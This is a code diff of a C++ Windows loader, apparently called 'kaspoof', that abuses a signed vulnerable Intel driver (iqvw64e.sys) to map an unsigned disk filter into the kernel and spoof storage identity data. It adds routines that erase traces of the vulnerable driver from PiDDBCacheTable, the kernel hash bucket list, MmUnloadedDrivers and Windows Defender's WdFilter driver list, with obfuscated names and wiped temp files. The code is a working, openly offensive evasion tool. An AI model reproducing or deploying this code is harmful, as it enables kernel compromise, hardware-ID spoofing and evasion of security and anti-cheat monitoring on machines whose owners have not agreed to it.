@@ -1,21 +1,27 @@
-// OemCfgLoader.cpp - free BYOVD loader for the kaspoof disk filter.
+// OemCfgLoader.cpp - free BYOVD loader for the kaspoof disk filter (V4).
 //
-// Loads the signed vulnerable Intel Ethernet diagnostics driver (iqvw64e.sys)
-// as a temporary service, uses its arbitrary kernel read/write/map primitives
-// to temporarily clear ci.dll!g_CiOptions, starts the unsigned OemCfgFilter
-// kernel service, then restores g_CiOptions and unloads the vulnerable driver.
+// Embeds XOR-obfuscated iqvw64e.sys + OemCfgFilter.sys. At load time it writes
+// iqvw64e.sys to a random temp path under a matching random service name,
+// cleans the vulnerable driver's kernel traces (PiDDBCacheTable,
+// g_KernelHashBucketList, MmUnloadedDrivers, WdFilter RuntimeDriversList) while
+// its kernel read/write primitives are available, manually maps the filter into
+// executable kernel pool with IoCreateDriver (PE header wiped afterwards), then
+// overwrites/deletes the temp file and unloads/removes the vulnerable service.
+// DSE is never toggled.
 //
 // The disk filter (lab/driver/OemCfgFilter.c) attaches to the existing
 // \Device\HarddiskN\DRN stacks at runtime and intercepts storage identity
 // IOCTLs. It does not need UpperFilters or a boot-start service, and is
-// reloaded after each reboot (two-phase design).
+// reloaded after each reboot (two-phase design). Its control device/symlink
+// names and sensitive strings are seed-derived/obfuscated.
 //
 // Commands:
-//   probe  <vuln.sys>                 print ci.dll CiPolicy candidate values
-//   load   <vuln.sys> <driver.sys> [seed]
+//   probe                             print ci.dll CiPolicy candidate values
+//   load [seed]                       map the filter with seed (default oemcfg-default)
 //   status                            exit 0 if the filter control device answers
-//   unload                            stop filter (keeps service registration)
-//   remove                            stop filter and remove service key
+//   unload                            keep filter attached until reboot, keep seed
+//   remove                            keep filter attached, remove old keys/seed
+//   test-traces                       load/unload iqvw64e and exercise trace cleanup
 //
 // Exit codes: 0 ok, 1 failure, 2 usage.
 
@@ -56,7 +62,9 @@ typedef NTSTATUS(NTAPI* RtlAdjustPrivilegeFn)(ULONG, BOOLEAN, BOOLEAN, PBOOLEAN)
 static std::wstring g_vulnServiceName;
 static std::wstring g_vulnServiceRegPath;
 static std::wstring g_vulnTempPath;
-static const wchar_t* kFilterCtlPath = L"\\\\.\\OemCfgFilterCtl";
+static size_t g_vulnRawSize = 0;
+static void CleanDriverTraces(const std::vector<uint8_t>& raw);
+static std::wstring g_filterCtlPath;
 static const wchar_t* kSeedRegPath = L"SOFTWARE\\OemCfg";
 static const wchar_t* kOldFilterRegPath = L"SYSTEM\\CurrentControlSet\\Services\\OemCfgFilter";
 
@@ -200,6 +208,27 @@ static bool RegSetString(HKEY root, const wchar_t* subkey, const wchar_t* name, 
     return rc == ERROR_SUCCESS;
 }
 
+static bool RegGetString(HKEY root, const wchar_t* subkey, const wchar_t* name, std::wstring* out) {
+    if (!out) return false;
+    out->clear();
+    HKEY key = nullptr;
+    if (RegOpenKeyExW(root, subkey, 0, KEY_QUERY_VALUE, &key) != ERROR_SUCCESS) return false;
+    DWORD type = 0, size = 0;
+    LONG rc = RegQueryValueExW(key, name, nullptr, &type, nullptr, &size);
+    if (rc != ERROR_SUCCESS || type != REG_SZ || size < sizeof(wchar_t) || size > 4096) {
+        RegCloseKey(key);
+        return false;
+    }
+    std::vector<wchar_t> buf(size / sizeof(wchar_t) + 1, 0);
+    rc = RegQueryValueExW(key, name, nullptr, &type, (LPBYTE)buf.data(), &size);
+    RegCloseKey(key);
+    if (rc != ERROR_SUCCESS || type != REG_SZ) return false;
+    buf.back() = 0;
+    *out = buf.data();
+    while (!out->empty() && out->back() == 0) out->pop_back();
+    return !out->empty();
+}
+
 static bool DeleteRegTree(HKEY root, const wchar_t* subkey) {
     return RegDeleteTreeW(root, subkey) == ERROR_SUCCESS;
 }
@@ -260,15 +289,16 @@ static bool LoadVulnDriver(const std::vector<uint8_t>& raw, std::wstring* err) {
     }
     wchar_t tmpDir[MAX_PATH]{};
     if (!GetTempPathW(MAX_PATH, tmpDir)) { *err = L"GetTempPathW failed"; return false; }
-    g_vulnTempPath = std::wstring(tmpDir) + L"oc_" + RandomHex(16) + L".sys";
+    g_vulnServiceName = L"oc" + RandomHex(14);
+    g_vulnTempPath = std::wstring(tmpDir) + g_vulnServiceName;
+    g_vulnRawSize = raw.size();
     HANDLE hf = CreateFileW(g_vulnTempPath.c_str(), GENERIC_WRITE, 0, nullptr, CREATE_ALWAYS,
                             FILE_ATTRIBUTE_TEMPORARY, nullptr);
-    if (hf == INVALID_HANDLE_VALUE || !hf) { *err = L"failed to create temp vulnerable driver file"; g_vulnTempPath.clear(); return false; }
+    if (hf == INVALID_HANDLE_VALUE || !hf) { *err = L"failed to create temp vulnerable driver file"; g_vulnTempPath.clear(); g_vulnServiceName.clear(); return false; }
     DWORD written = 0;
     BOOL wok = WriteFile(hf, raw.data(), (DWORD)raw.size(), &written, nullptr);
     CloseHandle(hf);
-    if (!wok || written != raw.size()) { DeleteFileW(g_vulnTempPath.c_str()); g_vulnTempPath.clear(); *err = L"failed to write temp vulnerable driver"; return false; }
-    g_vulnServiceName = L"oc" + RandomHex(14);
+    if (!wok || written != raw.size()) { DeleteFileW(g_vulnTempPath.c_str()); g_vulnTempPath.clear(); g_vulnServiceName.clear(); *err = L"failed to write temp vulnerable driver"; return false; }
     g_vulnServiceRegPath = L"SYSTEM\\CurrentControlSet\\Services\\" + g_vulnServiceName;
     if (!WriteServiceKey(g_vulnServiceRegPath.c_str(), g_vulnTempPath)) {
         DeleteFileW(g_vulnTempPath.c_str()); g_vulnTempPath.clear();
@@ -296,6 +326,7 @@ static bool LoadVulnDriver(const std::vector<uint8_t>& raw, std::wstring* err) {
         DeleteFileW(g_vulnTempPath.c_str()); g_vulnTempPath.clear();
         return false;
     }
+    CleanDriverTraces(raw);
     return true;
 }
 
@@ -314,14 +345,19 @@ static void UnloadVulnDriver() {
     if (!g_vulnTempPath.empty()) {
         HANDLE h = CreateFileW(g_vulnTempPath.c_str(), GENERIC_WRITE, 0, nullptr, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, nullptr);
         if (h != INVALID_HANDLE_VALUE && h) {
-            std::vector<uint8_t> zeros(4096, 0);
+            std::vector<uint8_t> fill(65536, 0);
             DWORD wr = 0;
-            for (int i = 0; i < 8; ++i) WriteFile(h, zeros.data(), (DWORD)zeros.size(), &wr, nullptr);
+            size_t total = g_vulnRawSize + 4096;
+            for (size_t off = 0; off < total; off += fill.size()) {
+                size_t chunk = total - off < fill.size() ? total - off : fill.size();
+                WriteFile(h, fill.data(), (DWORD)chunk, &wr, nullptr);
+            }
             CloseHandle(h);
         }
         DeleteFileW(g_vulnTempPath.c_str());
         g_vulnTempPath.clear();
     }
+    g_vulnRawSize = 0;
     g_vulnServiceName.clear();
     g_vulnServiceRegPath.clear();
 }
@@ -388,7 +424,8 @@ static bool WriteKernelRo(uint64_t address, const void* buffer, uint32_t size) {
     return ok;
 }
 
-static uint64_t GetModuleBase(const wchar_t* leafName) {
+static uint64_t GetModuleInfo(const wchar_t* leafName, uint64_t* outSize) {
+    if (outSize) *outSize = 0;
     ULONG len = 0;
     g_NtQuerySystemInformation(11 /*SystemModuleInformation*/, nullptr, 0, &len);
     if (!len) return 0;
@@ -405,11 +442,13 @@ static uint64_t GetModuleBase(const wchar_t* leafName) {
         size_t pos = wpath.find_last_of(L"\\/");
         std::wstring leaf = pos == std::wstring::npos ? wpath : wpath.substr(pos + 1);
         if (_wcsicmp(leaf.c_str(), leafName) == 0) {
+            if (outSize) *outSize = modules->Modules[i].ImageSize;
             return (uint64_t)(uintptr_t)modules->Modules[i].ImageBase;
         }
     }
     return 0;
 }
+static uint64_t GetModuleBase(const wchar_t* leafName) { return GetModuleInfo(leafName, nullptr); }
 
 typedef struct _CI_SECTION_INFO {
     uint64_t base = 0;
@@ -550,6 +589,486 @@ static uint64_t CallKernelFunction(uint64_t target, uint64_t a1, uint64_t a2, ui
     uint64_t result = ((KernelCallFn)(uintptr_t)userNtAddAtom)(a1, a2, a3, a4);
     WriteKernelRo(kernelNtAddAtom, original, sizeof(original));
     return result;
+}
+
+
+// ---------------------------------------------------------------------------
+// Kernel driver trace cleanup
+// ---------------------------------------------------------------------------
+typedef struct _TRACE_SYSTEM_HANDLE_ENTRY {
+    PVOID Object;
+    HANDLE UniqueProcessId;
+    HANDLE HandleValue;
+    ULONG GrantedAccess;
+    USHORT CreatorBackTraceIndex;
+    USHORT ObjectTypeIndex;
+    ULONG HandleAttributes;
+    ULONG Reserved;
+} TRACE_SYSTEM_HANDLE_ENTRY;
+
+typedef struct _TRACE_SYSTEM_HANDLE_INFORMATION_EX {
+    ULONG_PTR HandleCount;
+    ULONG_PTR Reserved;
+    TRACE_SYSTEM_HANDLE_ENTRY Handles[1];
+} TRACE_SYSTEM_HANDLE_INFORMATION_EX;
+
+typedef struct _TRACE_RTL_BALANCED_LINKS {
+    struct _TRACE_RTL_BALANCED_LINKS* Parent;
+    struct _TRACE_RTL_BALANCED_LINKS* LeftChild;
+    struct _TRACE_RTL_BALANCED_LINKS* RightChild;
+    CHAR Balance;
+    UCHAR Reserved[3];
+} TRACE_RTL_BALANCED_LINKS;
+
+typedef struct _TRACE_RTL_AVL_TABLE {
+    TRACE_RTL_BALANCED_LINKS BalancedRoot;
+    PVOID OrderedPointer;
+    ULONG WhichOrderedElement;
+    ULONG NumberGenericTableElements;
+    ULONG DepthOfTree;
+    PVOID RestartKey;
+    ULONG DeleteCount;
+    PVOID CompareRoutine;
+    PVOID AllocateRoutine;
+    PVOID FreeRoutine;
+    PVOID TableContext;
+} TRACE_RTL_AVL_TABLE;
+
+typedef struct _TRACE_PIDDB_CACHE_ENTRY {
+    LIST_ENTRY List;
+    UNICODE_STRING DriverName;
+    ULONG TimeDateStamp;
+    NTSTATUS LoadStatus;
+    char pad[16];
+} TRACE_PIDDB_CACHE_ENTRY;
+
+typedef struct _TRACE_HASH_BUCKET_ENTRY {
+    struct _TRACE_HASH_BUCKET_ENTRY* Next;
+    UNICODE_STRING DriverName;
+    ULONG CertHash[5];
+} TRACE_HASH_BUCKET_ENTRY;
+
+struct TraceSectionBlob {
+    uint64_t base = 0;
+    uint64_t addr = 0;
+    std::vector<uint8_t> data;
+};
+
+static bool IsKernelAddress(uint64_t a) { return a >= 0xFFFF800000000000ULL; }
+
+static bool LoadKernelSection(const wchar_t* moduleName, const char* sectionName, TraceSectionBlob* out) {
+    if (!out) return false;
+    out->base = GetModuleBase(moduleName);
+    out->addr = 0;
+    out->data.clear();
+    if (!out->base) return false;
+    BYTE hdr[0x1000]{};
+    if (!ReadKernel(out->base, hdr, sizeof(hdr))) return false;
+    auto* dos = (IMAGE_DOS_HEADER*)hdr;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE || dos->e_lfanew <= 0) return false;
+    uint32_t ntOff = (uint32_t)dos->e_lfanew;
+    if (ntOff + sizeof(IMAGE_NT_HEADERS64) > sizeof(hdr)) return false;
+    auto* nt = (IMAGE_NT_HEADERS64*)(hdr + ntOff);
+    if (nt->Signature != IMAGE_NT_SIGNATURE || nt->OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC) return false;
+    WORD nsec = nt->FileHeader.NumberOfSections;
+    if (!nsec || nsec > 96) return false;
+    uint64_t shAddr = out->base + ntOff + sizeof(DWORD) + sizeof(IMAGE_FILE_HEADER) + nt->FileHeader.SizeOfOptionalHeader;
+    std::vector<IMAGE_SECTION_HEADER> secs(nsec);
+    if (!ReadKernel(shAddr, secs.data(), (uint64_t)nsec * sizeof(IMAGE_SECTION_HEADER))) return false;
+    for (WORD i = 0; i < nsec; ++i) {
+        char nm[9]{};
+        memcpy(nm, secs[i].Name, 8);
+        if (_stricmp(nm, sectionName) != 0) continue;
+        uint32_t size = secs[i].Misc.VirtualSize ? secs[i].Misc.VirtualSize : secs[i].SizeOfRawData;
+        if (!secs[i].VirtualAddress || !size || size > 64u * 1024u * 1024u) return false;
+        out->addr = out->base + secs[i].VirtualAddress;
+        out->data.resize(size);
+        if (!ReadKernel(out->addr, out->data.data(), size)) {
+            out->data.clear();
+            out->addr = 0;
+            return false;
+        }
+        return true;
+    }
+    return false;
+}
+
+static uint64_t FindInBlob(const TraceSectionBlob& sec, const char* pat, const char* mask, int* outCount = nullptr) {
+    size_t plen = strlen(mask);
+    int count = 0;
+    uint64_t first = 0;
+    if (!plen || sec.data.size() < plen) {
+        if (outCount) *outCount = 0;
+        return 0;
+    }
+    for (size_t i = 0; i + plen <= sec.data.size(); ++i) {
+        size_t j = 0;
+        for (; j < plen; ++j) {
+            if (mask[j] == 'x' && sec.data[i + j] != (uint8_t)pat[j]) break;
+        }
+        if (j == plen) {
+            if (!first) first = sec.addr + i;
+            if (++count >= 2) break;
+        }
+    }
+    if (outCount) *outCount = count;
+    return first;
+}
+
+static uint64_t ResolveRelativeAddress(uint64_t instruction, uint32_t offset, uint32_t instructionSize) {
+    int32_t disp = 0;
+    if (!instruction || !ReadKernel(instruction + offset, &disp, sizeof(disp))) return 0;
+    return (uint64_t)((int64_t)instruction + (int64_t)instructionSize + (int64_t)disp);
+}
+
+static void AsciiLowerW(std::wstring& s) {
+    for (auto& c : s) {
+        if (c >= L'A' && c <= L'Z') c = (wchar_t)(c + 32);
+    }
+}
+
+static bool KernelExclusiveLock(uint64_t fn, uint64_t lockAddr) {
+    if (!fn || !lockAddr) return false;
+    uint64_t r = CallKernelFunction(fn, lockAddr, 1, 0, 0);
+    return (r & 0xFFu) != 0;
+}
+
+static void KernelReleaseLock(uint64_t fn, uint64_t lockAddr) {
+    if (fn && lockAddr) CallKernelFunction(fn, lockAddr, 0, 0, 0);
+}
+
+static const wchar_t* CleanPiDDBCache(const TraceSectionBlob& ntPage, uint64_t ntBase,
+                                      const wchar_t* driverName, uint32_t timestamp) {
+    // PiDDBLock and PiDDBCacheTable signatures (kdmapper patterns for 20H2-24H2+).
+    const char* lockPat1 = "\x8B\xD8\x85\xC0\x0F\x88\x00\x00\x00\x00\x65\x48\x8B\x04\x25\x00\x00\x00\x00\x66\xFF\x88\x00\x00\x00\x00\xB2\x01\x48\x8D\x0D\x00\x00\x00\x00\xE8\x00\x00\x00\x00\x4C\x8B\x00\x24";
+    const char* lockMask1 = "xxxxxx????xxxxx????xxx????xxxxx????x????xx?x";
+    const char* lockPat2 = "\x48\x8B\x0D\x00\x00\x00\x00\x48\x85\xC9\x0F\x85\x00\x00\x00\x00\x48\x8D\x0D\x00\x00\x00\x00\xE8\x00\x00\x00\x00\xE8";
+    const char* lockMask2 = "xxx????xxxxx????xxx????x????x";
+    const char* lockPat3 = "\x8B\xD8\x85\xC0\x0F\x88\x00\x00\x00\x00\x65\x48\x8B\x04\x25\x00\x00\x00\x00\x48\x8D\x0D\x00\x00\x00\x00\xB2\x01\x66\xFF\x88\x00\x00\x00\x00\x90\xE8\x00\x00\x00\x00\x4C\x8B\x00\x24";
+    const char* lockMask3 = "xxxxxx????xxxxx????xxx????xxxxx????xx????xx?x";
+    const char* tablePat1 = "\x66\x03\xD2\x48\x8D\x0D";
+    const char* tableMask1 = "xxxxxx";
+    const char* tablePat2 = "\x48\x8B\xF9\x33\xC0\x48\x8D\x0D";
+    const char* tableMask2 = "xxxxxxxx";
+
+    uint64_t lockAddr = 0;
+    uint64_t hit = FindInBlob(ntPage, lockPat1, lockMask1);
+    if (hit) {
+        uint64_t p = ResolveRelativeAddress(hit + 28, 3, 7);
+        if (IsKernelAddress(p)) lockAddr = p;
+    }
+    if (!lockAddr) {
+        hit = FindInBlob(ntPage, lockPat2, lockMask2);
+        if (hit) {
+            uint64_t p = ResolveRelativeAddress(hit + 16, 3, 7);
+            if (IsKernelAddress(p)) lockAddr = p;
+        }
+    }
+    if (!lockAddr) {
+        hit = FindInBlob(ntPage, lockPat3, lockMask3);
+        if (hit) {
+            uint64_t p = ResolveRelativeAddress(hit + 19, 3, 7);
+            if (IsKernelAddress(p)) lockAddr = p;
+        }
+    }
+    uint64_t tableAddr = 0;
+    hit = FindInBlob(ntPage, tablePat1, tableMask1);
+    if (hit) {
+        uint64_t p = ResolveRelativeAddress(hit, 6, 10);
+        if (IsKernelAddress(p)) tableAddr = p;
+    }
+    if (!tableAddr) {
+        hit = FindInBlob(ntPage, tablePat2, tableMask2);
+        if (hit) {
+            uint64_t p = ResolveRelativeAddress(hit, 8, 12);
+            if (IsKernelAddress(p)) tableAddr = p;
+        }
+    }
+    if (!lockAddr || !tableAddr) return L"not_found";
+
+    uint64_t acquire = GetKernelExport(ntBase, "ExAcquireResourceExclusiveLite");
+    uint64_t release = GetKernelExport(ntBase, "ExReleaseResourceLite");
+    uint64_t lookup = GetKernelExport(ntBase, "RtlLookupElementGenericTableAvl");
+    uint64_t del = GetKernelExport(ntBase, "RtlDeleteElementGenericTableAvl");
+    if (!acquire || !release || !lookup || !del) return L"failed";
+
+    TRACE_PIDDB_CACHE_ENTRY local{};
+    size_t nlen = wcslen(driverName);
+    local.DriverName.Buffer = (PWSTR)driverName;
+    local.DriverName.Length = (USHORT)(nlen * 2);
+    local.DriverName.MaximumLength = (USHORT)(nlen * 2 + 2);
+    local.TimeDateStamp = timestamp;
+
+    if (!KernelExclusiveLock(acquire, lockAddr)) return L"failed";
+    uint64_t found = CallKernelFunction(lookup, tableAddr, (uint64_t)(uintptr_t)&local, 0, 0);
+    if (!found) {
+        KernelReleaseLock(release, lockAddr);
+        return L"not_found";
+    }
+    uint64_t nextEntry = 0, prevEntry = 0;
+    if (ReadKernel(found, &nextEntry, sizeof(nextEntry)) &&
+        ReadKernel(found + 8, &prevEntry, sizeof(prevEntry)) &&
+        IsKernelAddress(nextEntry) && IsKernelAddress(prevEntry)) {
+        WriteKernel(prevEntry, &nextEntry, sizeof(nextEntry));       // prev->Flink
+        WriteKernel(nextEntry + 8, &prevEntry, sizeof(prevEntry));   // next->Blink
+    }
+    bool deleted = CallKernelFunction(del, tableAddr, found, 0, 0) != 0;
+    if (deleted) {
+        uint32_t delCount = 0;
+        uint64_t cntAddr = tableAddr + offsetof(TRACE_RTL_AVL_TABLE, DeleteCount);
+        if (ReadKernel(cntAddr, &delCount, sizeof(delCount)) && delCount > 0) {
+            delCount--;
+            WriteKernel(cntAddr, &delCount, sizeof(delCount));
+        }
+    }
+    KernelReleaseLock(release, lockAddr);
+    return deleted ? L"cleaned" : L"failed";
+}
+
+static const wchar_t* CleanKernelHashBucket(const wchar_t* driverName) {
+    TraceSectionBlob ci;
+    if (!LoadKernelSection(L"ci.dll", "PAGE", &ci)) return L"not_found";
+    const char* sigPat = "\x48\x8B\x1D\x00\x00\x00\x00\xEB\x00\xF7\x43\x40\x00\x20\x00\x00";
+    const char* sigMask = "xxx????x?xxxxxxx";
+    uint64_t sig = FindInBlob(ci, sigPat, sigMask);
+    if (!sig) return L"not_found";
+
+    uint64_t lockInstr = 0;
+    if (sig > ci.addr) {
+        uint64_t start = (sig - ci.addr) > 50 ? sig - 50 : ci.addr;
+        size_t off = (size_t)(start - ci.addr);
+        size_t end = (size_t)(sig - ci.addr);
+        if (end > ci.data.size()) end = ci.data.size();
+        for (size_t i = off; i + 3 <= end; ++i) {
+            if (ci.data[i] == 0x48 && ci.data[i + 1] == 0x8D && ci.data[i + 2] == 0x0D) {
+                lockInstr = ci.addr + i;
+                break;
+            }
+        }
+    }
+    if (!lockInstr) return L"not_found";
+
+    uint64_t listAddr = ResolveRelativeAddress(sig, 3, 7);
+    uint64_t lockAddr = ResolveRelativeAddress(lockInstr, 3, 7);
+    if (!IsKernelAddress(listAddr) || !IsKernelAddress(lockAddr)) return L"failed";
+
+    uint64_t ntBase = GetModuleBase(L"ntoskrnl.exe");
+    uint64_t acquire = GetKernelExport(ntBase, "ExAcquireResourceExclusiveLite");
+    uint64_t release = GetKernelExport(ntBase, "ExReleaseResourceLite");
+    uint64_t freePool = GetKernelExport(ntBase, "ExFreePool");
+    if (!acquire || !release || !freePool) return L"failed";
+    if (!KernelExclusiveLock(acquire, lockAddr)) return L"failed";
+
+    uint64_t first = 0;
+    if (!ReadKernel(listAddr, &first, sizeof(first))) {
+        KernelReleaseLock(release, lockAddr);
+        return L"failed";
+    }
+    if (!first) {
+        KernelReleaseLock(release, lockAddr);
+        return L"not_found";
+    }
+    std::wstring lname = driverName;
+    AsciiLowerW(lname);
+    uint64_t prevLinkAddr = listAddr;
+    uint64_t entry = first;
+    bool cleaned = false;
+    for (int iter = 0; iter < 4096 && IsKernelAddress(entry); ++iter) {
+        uint64_t next = 0;
+        if (!ReadKernel(entry, &next, sizeof(next))) break;
+        UNICODE_STRING us{};
+        if (ReadKernel(entry + offsetof(TRACE_HASH_BUCKET_ENTRY, DriverName), &us, sizeof(us)) &&
+            us.Length > 0 && us.Length < 1024 && IsKernelAddress((uint64_t)us.Buffer)) {
+            std::vector<wchar_t> wbuf((size_t)us.Length / 2 + 1, 0);
+            if (ReadKernel((uint64_t)us.Buffer, wbuf.data(), us.Length)) {
+                wbuf[us.Length / 2] = 0;
+                std::wstring s(wbuf.data());
+                AsciiLowerW(s);
+                if (s.find(lname) != std::wstring::npos) {
+                    if (WriteKernel(prevLinkAddr, &next, sizeof(next))) {
+                        CallKernelFunction(freePool, entry, 0, 0, 0);
+                        cleaned = true;
+                    }
+                    break;
+                }
+            }
+        }
+        prevLinkAddr = entry;
+        entry = next;
+    }
+    KernelReleaseLock(release, lockAddr);
+    return cleaned ? L"cleaned" : L"not_found";
+}
+
+static const wchar_t* CleanUnloadedDriverTrace() {
+    if (g_vulnDevice == INVALID_HANDLE_VALUE || !g_vulnDevice || !g_NtQuerySystemInformation) return L"failed";
+    ULONG len = 0;
+    g_NtQuerySystemInformation(64 /*SystemExtendedHandleInformation*/, nullptr, 0, &len);
+    if (!len) return L"failed";
+    std::vector<BYTE> buf;
+    NTSTATUS st = (NTSTATUS)0xC0000004L;
+    for (int attempt = 0; attempt < 8; ++attempt) {
+        buf.resize((size_t)len + 0x1000);
+        ULONG ret = 0;
+        st = g_NtQuerySystemInformation(64, buf.data(), (ULONG)buf.size(), &ret);
+        if (st == 0) break;
+        if ((uint32_t)st != 0xC0000004u) break;
+        len = ret > buf.size() ? ret : (ULONG)(buf.size() * 2);
+        if (len > 64u * 1024u * 1024u) return L"failed";
+    }
+    if (st != 0) return L"failed";
+    auto* info = (TRACE_SYSTEM_HANDLE_INFORMATION_EX*)buf.data();
+    uint64_t object = 0;
+    uintptr_t pid = (uintptr_t)GetCurrentProcessId();
+    for (ULONG_PTR i = 0; i < info->HandleCount; ++i) {
+        if ((uintptr_t)info->Handles[i].UniqueProcessId != pid) continue;
+        if (info->Handles[i].HandleValue == g_vulnDevice) {
+            object = (uint64_t)(uintptr_t)info->Handles[i].Object;
+            break;
+        }
+    }
+    if (!object) return L"failed";
+    uint64_t deviceObject = 0, driverObject = 0, driverSection = 0;
+    if (!ReadKernel(object + 8, &deviceObject, sizeof(deviceObject)) || !deviceObject) return L"failed";
+    if (!ReadKernel(deviceObject + 8, &driverObject, sizeof(driverObject)) || !driverObject) return L"failed";
+    if (!ReadKernel(driverObject + 0x28, &driverSection, sizeof(driverSection)) || !driverSection) return L"failed";
+    UNICODE_STRING baseName{};
+    if (!ReadKernel(driverSection + 0x58, &baseName, sizeof(baseName))) return L"failed";
+    if (!baseName.Length) return L"cleaned";
+    bool match = false;
+    if (baseName.Length < 512 && IsKernelAddress((uint64_t)baseName.Buffer)) {
+        std::vector<wchar_t> wbuf((size_t)baseName.Length / 2 + 1, 0);
+        if (ReadKernel((uint64_t)baseName.Buffer, wbuf.data(), baseName.Length)) {
+            wbuf[baseName.Length / 2] = 0;
+            std::wstring s(wbuf.data());
+            if (s.find(g_vulnServiceName) != std::wstring::npos) match = true;
+        }
+    }
+    if (!match) return L"failed";
+    UNICODE_STRING cleared = baseName;
+    cleared.Length = 0;
+    if (!WriteKernel(driverSection + 0x58, &cleared, sizeof(cleared))) return L"failed";
+    return L"cleaned";
+}
+
+static const wchar_t* CleanWdFilterDriverList(const wchar_t* driverName) {
+    uint64_t wdfSize = 0;
+    uint64_t wdfBase = GetModuleInfo(L"WdFilter.sys", &wdfSize);
+    if (!wdfBase || !wdfSize) return L"skipped";
+    TraceSectionBlob wd;
+    if (!LoadKernelSection(L"WdFilter.sys", "PAGE", &wd)) return L"not_found";
+
+    const char* listPat = "\x48\x8B\x0D\x00\x00\x00\x00\xFF\x05";
+    const char* listMask = "xxx????xx";
+    const char* countPat = "\xFF\x05\x00\x00\x00\x00\x48\x39\x11";
+    const char* countMask = "xx????xxx";
+    const char* freePat1 = "\x89\x00\x08\xE8\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\xE9";
+    const char* freeMask1 = "x?xx???????????x";
+    const char* freePat2 = "\x89\x00\x08\x00\x00\x00\xE8\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\xE9";
+    const char* freeMask2 = "x?x???x???????????x";
+
+    uint64_t listSig = FindInBlob(wd, listPat, listMask);
+    uint64_t countSig = FindInBlob(wd, countPat, countMask);
+    if (!listSig || !countSig) return L"not_found";
+    uint64_t freeInstr = 0;
+    uint64_t freeSig = FindInBlob(wd, freePat1, freeMask1);
+    if (freeSig) freeInstr = freeSig + 3;
+    else {
+        freeSig = FindInBlob(wd, freePat2, freeMask2);
+        if (freeSig) freeInstr = freeSig + 6;
+    }
+    if (!freeInstr) return L"not_found";
+
+    uint64_t listHead = ResolveRelativeAddress(listSig, 3, 7) - 8;
+    uint64_t countAddr = ResolveRelativeAddress(countSig, 2, 6);
+    uint64_t arrayAddr = 0;
+    if (!ReadKernel(countAddr + 8, &arrayAddr, sizeof(arrayAddr)) || !IsKernelAddress(arrayAddr)) return L"failed";
+    uint64_t freeFn = ResolveRelativeAddress(freeInstr, 1, 5);
+    auto inModule = [&](uint64_t a) { return a >= wdfBase && a < wdfBase + wdfSize; };
+    if (!inModule(listHead) || !inModule(countAddr) || !inModule(freeFn)) return L"failed";
+
+    std::wstring lname = driverName;
+    AsciiLowerW(lname);
+    uint64_t entry = 0;
+    if (!ReadKernel(listHead, &entry, sizeof(entry))) return L"failed";
+    for (int iter = 0; iter < 1024 && IsKernelAddress(entry) && entry != listHead; ++iter) {
+        uint64_t nextLink = 0;
+        if (!ReadKernel(entry, &nextLink, sizeof(nextLink))) break;
+        UNICODE_STRING us{};
+        if (ReadKernel(entry + 0x10, &us, sizeof(us)) &&
+            us.Length > 0 && us.Length < 1024 && IsKernelAddress((uint64_t)us.Buffer)) {
+            std::vector<wchar_t> wbuf((size_t)us.Length / 2 + 1, 0);
+            if (ReadKernel((uint64_t)us.Buffer, wbuf.data(), us.Length)) {
+                wbuf[us.Length / 2] = 0;
+                std::wstring s(wbuf.data());
+                AsciiLowerW(s);
+                if (s.find(lname) != std::wstring::npos) {
+                    uint64_t sameIndexList = entry - 0x10;
+                    bool removedArray = false;
+                    for (int k = 0; k < 256; ++k) {
+                        uint64_t val = 0;
+                        if (!ReadKernel(arrayAddr + (uint64_t)k * 8, &val, sizeof(val))) break;
+                        if (val == sameIndexList) {
+                            uint64_t sentinel = countAddr + 1;
+                            if (WriteKernel(arrayAddr + (uint64_t)k * 8, &sentinel, sizeof(sentinel))) removedArray = true;
+                            break;
+                        }
+                    }
+                    if (!removedArray) return L"failed";
+                    uint64_t nextEntry = 0, prevEntry = 0;
+                    if (!ReadKernel(entry, &nextEntry, sizeof(nextEntry)) ||
+                        !ReadKernel(entry + 8, &prevEntry, sizeof(prevEntry))) return L"failed";
+                    if (IsKernelAddress(nextEntry) && IsKernelAddress(prevEntry)) {
+                        WriteKernel(nextEntry + 8, &prevEntry, sizeof(prevEntry));
+                        WriteKernel(prevEntry, &nextEntry, sizeof(nextEntry));
+                    }
+                    ULONG count = 0;
+                    if (ReadKernel(countAddr, &count, sizeof(count)) && count > 0) {
+                        count--;
+                        WriteKernel(countAddr, &count, sizeof(count));
+                    }
+                    uint64_t driverInfo = entry - 0x20;
+                    USHORT magic = 0;
+                    if (ReadKernel(driverInfo, &magic, sizeof(magic)) && magic == 0xDA18) {
+                        CallKernelFunction(freeFn, driverInfo, 0, 0, 0);
+                    }
+                    return L"cleaned";
+                }
+            }
+        }
+        entry = nextLink;
+    }
+    return L"not_found";
+}
+
+static void CleanDriverTraces(const std::vector<uint8_t>& raw) {
+    const wchar_t* piddb = L"skipped";
+    const wchar_t* hash = L"skipped";
+    const wchar_t* unloaded = L"skipped";
+    const wchar_t* wdf = L"skipped";
+    uint32_t timestamp = 0;
+    if (raw.size() >= sizeof(IMAGE_DOS_HEADER)) {
+        auto* dos = (const IMAGE_DOS_HEADER*)raw.data();
+        if (dos->e_magic == IMAGE_DOS_SIGNATURE && dos->e_lfanew > 0) {
+            uint32_t off = (uint32_t)dos->e_lfanew;
+            if ((size_t)off + sizeof(IMAGE_NT_HEADERS64) <= raw.size()) {
+                auto* nt = (const IMAGE_NT_HEADERS64*)(raw.data() + off);
+                if (nt->Signature == IMAGE_NT_SIGNATURE) timestamp = nt->FileHeader.TimeDateStamp;
+            }
+        }
+    }
+    uint64_t ntBase = GetModuleBase(L"ntoskrnl.exe");
+    TraceSectionBlob ntPage;
+    if (ntBase && LoadKernelSection(L"ntoskrnl.exe", "PAGE", &ntPage)) {
+        piddb = CleanPiDDBCache(ntPage, ntBase, g_vulnServiceName.c_str(), timestamp);
+    } else {
+        piddb = L"failed";
+    }
+    hash = CleanKernelHashBucket(g_vulnServiceName.c_str());
+    unloaded = CleanUnloadedDriverTrace();
+    wdf = CleanWdFilterDriverList(g_vulnServiceName.c_str());
+    wprintf(L"trace_piddb=%ls trace_hash=%ls trace_unloaded=%ls trace_wdfilter=%ls\n",
+            piddb, hash, unloaded, wdf);
 }
 
